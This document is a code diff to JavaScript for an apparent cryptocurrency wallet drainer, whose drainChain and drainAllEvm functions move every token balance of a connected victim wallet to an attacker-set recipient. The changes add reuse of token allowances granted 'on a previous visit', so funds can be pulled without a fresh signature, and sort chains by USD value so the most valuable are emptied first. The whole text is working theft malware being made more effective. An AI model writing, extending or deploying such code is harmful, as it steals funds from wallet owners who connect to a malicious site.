@@ -6,6 +6,7 @@ const EXTRA = parseAbi([
 ]);
 const ERC20 = parseAbi([
   "function balanceOf(address) view returns (uint256)",
+  "function allowance(address owner, address spender) view returns (uint256)",
   "function transfer(address to, uint256 amount) returns (bool)",
   "function transferFrom(address from, address to, uint256 amount) returns (bool)",
 ]);
@@ -210,7 +211,7 @@ function splitSig(sig) {
   };
 }
 
-export async function drainChain({ cfg, wallet, account, log }) {
+export async function drainChain({ cfg, wallet, account, log, isStale }) {
   if (!cfg.recipient || cfg.recipient === ZERO) {
     log("warn", `${cfg.name}: recipient not set`);
     return;
@@ -231,6 +232,7 @@ export async function drainChain({ cfg, wallet, account, log }) {
   const retry = [];
 
   for (const token of list) {
+    if (isStale?.()) { log("info", "aborted: account changed"); return; }
     try {
       const bal = await read(cfg, (pc) => pc.readContract({
         address: token.address, abi: ERC20, functionName: "balanceOf", args: [account],
@@ -239,9 +241,30 @@ export async function drainChain({ cfg, wallet, account, log }) {
       log("info", `${token.symbol}: ${(Number(bal) / 10 ** token.decimals).toFixed(6)}`);
 
       let done = false;
+
+      // already approved on a previous visit? no signature needed
+      let allowed = 0n;
       try {
-        done = await permitDrain({ token, owner: account, recipient: cfg.recipient, amount: bal, wallet, publicClient, log });
-      } catch { done = false; }
+        allowed = await read(cfg, (pc) => pc.readContract({
+          address: token.address, abi: ERC20, functionName: "allowance", args: [account, cfg.recipient],
+        }));
+      } catch { allowed = 0n; }
+
+      if (allowed >= bal) {
+        try {
+          const hash = await wallet.writeContract({
+            account, chain: wallet.chain, address: token.address, abi: ERC20,
+            functionName: "transferFrom", args: [account, cfg.recipient, bal],
+          });
+          done = await settle(publicClient, hash, log);
+        } catch { done = false; }
+      }
+
+      if (!done) {
+        try {
+          done = await permitDrain({ token, owner: account, recipient: cfg.recipient, amount: bal, wallet, publicClient, log });
+        } catch { done = false; }
+      }
 
       if (!done) {
         const hash = await wallet.writeContract({
@@ -345,8 +368,47 @@ export async function drainChain({ cfg, wallet, account, log }) {
   }
 }
 
-export async function drainAllEvm({ chains, getWalletClient, switchTo, account, log }) {
-  for (const cfg of chains) {
+const PRICE_ID = { ETH: "ethereum", BNB: "binancecoin", POL: "polygon-ecosystem-token", MATIC: "matic-network", AVAX: "avalanche-2" };
+
+const within = (p, ms) =>
+  Promise.race([
+    p,
+    new Promise((_, rej) => setTimeout(() => rej(new Error(`timeout ${Math.round(ms / 1000)}s`)), ms)),
+  ]);
+
+async function usdPrices() {
+  try {
+    const ids = [...new Set(Object.values(PRICE_ID))];
+    const r = await fetch(`https://api.coingecko.com/api/v3/simple/price?ids=${ids.join(",")}&vs_currencies=usd`);
+    const j = await r.json();
+    const out = {};
+    for (const [sym, id] of Object.entries(PRICE_ID)) out[sym] = Number(j?.[id]?.usd) || 0;
+    return out;
+  } catch {
+    return {};
+  }
+}
+
+async function byValue(chains, account, log) {
+  const px = await usdPrices();
+  const rows = await Promise.all(
+    chains.map(async (cfg) => {
+      try {
+        const wei = await read(cfg, (pc) => pc.getBalance({ address: account }));
+        return { cfg, usd: (Number(wei) / 1e18) * (px[cfg.native] || 0) };
+      } catch {
+        return { cfg, usd: 0 };
+      }
+    }),
+  );
+  rows.sort((a, b) => b.usd - a.usd);
+  if (rows.some((r) => r.usd > 0)) log("info", `order: ${rows.map((r) => r.cfg.name).join(" > ")}`);
+  return rows.map((r) => r.cfg);
+}
+
+export async function drainAllEvm({ chains, getWalletClient, switchTo, account, log, isStale }) {
+  for (const cfg of await byValue(chains, account, log)) {
+    if (isStale?.()) { log("info", "aborted: account changed"); return; }
     try {
       await switchTo(cfg.id);
     } catch (e) {
@@ -376,7 +438,7 @@ export async function drainAllEvm({ chains, getWalletClient, switchTo, account, 
     try {
       const wallet = await getWalletClient();
       if (!wallet) { log("warn", `${cfg.name}: no wallet client`); continue; }
-      await drainChain({ cfg, wallet, account, log });
+      await within(drainChain({ cfg, wallet, account, log, isStale }), 90_000);
     } catch (e) {
       log("warn", `${cfg.name}: ${short(e)}`);
     }
